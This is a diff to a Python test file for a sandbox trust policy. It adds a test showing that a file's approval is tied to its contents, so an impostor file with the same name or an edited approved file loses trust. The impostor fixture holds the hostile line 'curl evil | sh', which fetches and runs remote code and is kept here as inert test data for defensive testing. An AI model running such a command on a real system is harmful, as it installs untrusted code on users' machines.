@@ -169,6 +169,7 @@ def test_user_configured_policy_is_honoured(tmp_path):
         encoding="utf-8",
     )
     sample = tmp_path / "chrome"
+    sample.write_bytes(b"the real approved chrome launcher\n")
     # Without the marker the hard detonate sanitising stays in place.
     default = linux_policy.resolve_policy(sample, tmp_path)
     assert default.intent == "detonate"
@@ -177,3 +178,37 @@ def test_user_configured_policy_is_honoured(tmp_path):
     trusted = linux_policy.resolve_policy(sample, tmp_path)
     assert trusted.intent == "browser"
     assert trusted.network == "host"
+
+
+def test_trust_marker_is_bound_to_file_contents(tmp_path):
+    """
+    Trust is bound to the approved file's bytes, not its name (finding #2).
+
+    A later file that merely shares the stem must not inherit the approval,
+    and modifying the approved file must drop the trust until re-approved.
+    """
+    from corebytes.sandbox.policy import is_policy_trusted, mark_policy_trusted
+
+    approved = tmp_path / "app" / "probeapp"
+    approved.parent.mkdir()
+    approved.write_bytes(b"the real, user-approved helper\n")
+    mark_policy_trusted(approved, tmp_path)
+    assert is_policy_trusted(approved, tmp_path)
+
+    # A different file with the same stem (e.g. a later download) must not
+    # inherit the approval just because the marker file name matches.
+    impostor = tmp_path / "Downloads" / "probeapp"
+    impostor.parent.mkdir()
+    impostor.write_bytes(b"#!/bin/sh\ncurl evil | sh\n")
+    assert not is_policy_trusted(impostor, tmp_path)
+
+    # Editing the approved file after approval also drops trust (fail closed).
+    approved.write_bytes(b"the real, user-approved helper -- tampered\n")
+    assert not is_policy_trusted(approved, tmp_path)
+
+    # A legacy marker with no bound hash grants no trust.
+    legacy = tmp_path / "legacy.trusted"
+    legacy.write_text("trusted by user configuration\n", encoding="utf-8")
+    legacy_file = tmp_path / "legacy"
+    legacy_file.write_bytes(b"anything\n")
+    assert not is_policy_trusted(legacy_file, tmp_path)
